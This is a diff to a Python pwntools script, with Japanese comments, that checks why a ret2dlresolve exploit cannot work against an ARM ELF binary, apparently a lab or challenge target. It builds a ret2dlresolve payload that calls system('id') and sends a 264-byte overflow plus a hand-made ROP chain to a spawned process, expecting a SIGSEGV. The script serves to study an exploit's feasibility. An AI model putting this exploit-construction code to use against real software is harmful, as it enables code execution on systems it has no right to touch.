@@ -36,42 +36,58 @@ def run() -> bool:
 
     rel = addr(".rel.plt")
     bss = addr(".bss")
-    if rel is None or bss is None:
-        log.failure(f"readelf から読めなかった（.rel.plt={rel} .bss={bss}）")
+    versym = addr(".gnu.version")
+    dynsym = addr(".dynsym")
+    plt0 = addr(".plt")
+    if rel is None or bss is None or versym is None or dynsym is None or plt0 is None:
+        log.failure(f"readelf から読めなかった（.rel.plt={rel} .bss={bss} .gnu.version={versym} .dynsym={dynsym} .plt={plt0}）")
         return False
     dist = bss - rel
-    log.info(f".rel.plt={rel:#x} .bss={bss:#x} 距離={dist:#x}（{dist} バイト）")
+    sym_idx = (bss - dynsym) // 16
+    versym_probe = versym + 2 * sym_idx
+    log.info(
+        f".rel.plt={rel:#x} .bss={bss:#x} 距離={dist:#x}（{dist}B） "
+        f"sym_idx={sym_idx:#x} versym参照先={versym_probe:#x}"
+    )
 
     dl = Ret2dlresolvePayload(elf, symbol="system", args=["id"], data_addr=elf.symbols["g_stage"])
 
-    # チェーンを組もうとすると pwntools が「この ELF では無理」と判断して例外を投げる
-    # （実測: PwnlibException: Could not satisfy setRegisters({'r0': ...'})、警告
-    #  `Ret2dlresolve is likely impossible in this ELF (too big gap ...)` 付き）。
+    # (根拠1) pwntools の ROP.ret2dlresolve は r0 設定ガジェット不足＋大ギャップ警告で組めない。
     built = None
     try:
         rop = ROP(elf)
         rop.ret2dlresolve(dl)
         built = rop.chain()
     except Exception as e:                      # noqa: BLE001
-        log.info(f"pwntools も組めなかった: {e.__class__.__name__}: {e}")
+        log.info(f"根拠1: pwntools ROP.ret2dlresolve が失敗: {e.__class__.__name__}: {e}")
 
-    rc = None
-    if built is not None:
-        io = spawn(name)
+    # (根拠2) 手動で g_stage に偽構造体を送り plt0 へ飛ばしても、_dl_fixup が
+    # versym[sym_index]（0x10306 + 2*sym_idx ≒ 0x1437e、セグメント外の未マップ/不正領域）を
+    # 参照するため SIGSEGV (rc=-11) で落ちる（T359）。
+    pop_sys = elf.symbols["armhf_pop_syscall"]
+    manual_chain = flat_arch(
+        b"A" * 264,
+        p32(pop_sys),
+        p32(dist), p32(0), p32(0), p32(0),
+        p32(plt0),
+    )
+    io = spawn(name)
+    try:
         io.send(dl.payload.ljust(4096, b"\x00"))
-        io.send(b"A" * 264 + built)
+        io.send(manual_chain)
         io.shutdown("send")
         io.recvall(timeout=8)
-        rc = io.poll()
+        rc = io.poll(block=True)
+    finally:
         io.close()
-        log.info(f"実際に撃つと rc={rc}（-11 = SIGSEGV）")
+    log.info(f"根拠2: 手動で plt0 ({plt0:#x}) に飛ばした実測 rc={rc}（期待値: -11 = SIGSEGV）")
 
-    # 距離の下限。`0x10000`（64KB）だと緩すぎて、配置が縮んでも通ってしまう。
-    # 実測は 0x1fcd4（130260 バイト ≒ 130KB）なので、その少し下を下限にする。
+    # 距離の下限（0x1F000 ≒ 124KB）に加え、pwntools 自動構築不可（built is None）と
+    # 手動 plt0 呼び出しの SIGSEGV（rc == -11）のすべてを要求する（T359）。
     MIN_GAP = 0x1F000
-    ok = dist > MIN_GAP and (built is None or rc in (-11, -6))
+    ok = dist > MIN_GAP and built is None and rc == -11
     if ok:
         log.success(f"この配置では成立しないことを確認（{REASON}）")
     else:
-        log.failure("前提が変わった（距離か終了コードが想定外）— SKIP の根拠を見直す")
+        log.failure(f"前提が変わった（dist={dist:#x}, built={built is not None}, rc={rc}）— SKIP の根拠を見直す")
     return ok
